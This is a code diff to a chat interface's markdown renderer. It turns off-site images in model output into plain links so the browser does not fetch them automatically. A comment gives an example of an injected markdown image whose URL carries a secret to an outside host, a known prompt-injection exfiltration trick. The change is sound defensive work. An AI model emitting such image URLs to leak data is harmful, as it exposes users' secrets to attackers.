@@ -157,10 +157,25 @@ function linkHtml(text, url) {
   return `<a href="${escapeHtml(safeUrl)}" target="_blank" rel="noopener noreferrer">${safeText}</a>`;
 }
 
+// Off-site images in model output render as a link, never an <img>: the
+// browser would fetch an <img> on render with no click, so an injected
+// ![](https://host/?d=<secret>) would leak data past the server's egress
+// controls. Same-origin images (generated images, uploads) stay inline.
 function imageHtml(alt, url, title) {
   const safeUrl = safeLinkUrl(url);
   if (!safeUrl || safeUrl.startsWith('#')) return escapeHtml(alt || '');
   const safeAlt = escapeHtml(alt || '');
+  let parsed;
+  try {
+    parsed = new URL(safeUrl, window.location.origin);
+  } catch (_) {
+    return safeAlt;
+  }
+  if (parsed.origin !== window.location.origin) {
+    const label = `image: ${parsed.host}`;
+    const tip = alt ? ` title="${safeAlt}"` : '';
+    return `<a href="${escapeHtml(parsed.href)}"${tip} target="_blank" rel="noopener noreferrer">[${escapeHtml(label)}]</a>`;
+  }
   const safeTitle = title ? ` title="${escapeHtml(title)}"` : '';
   return `<img src="${escapeHtml(safeUrl)}" alt="${safeAlt}"${safeTitle} loading="lazy" decoding="async">`;
 }
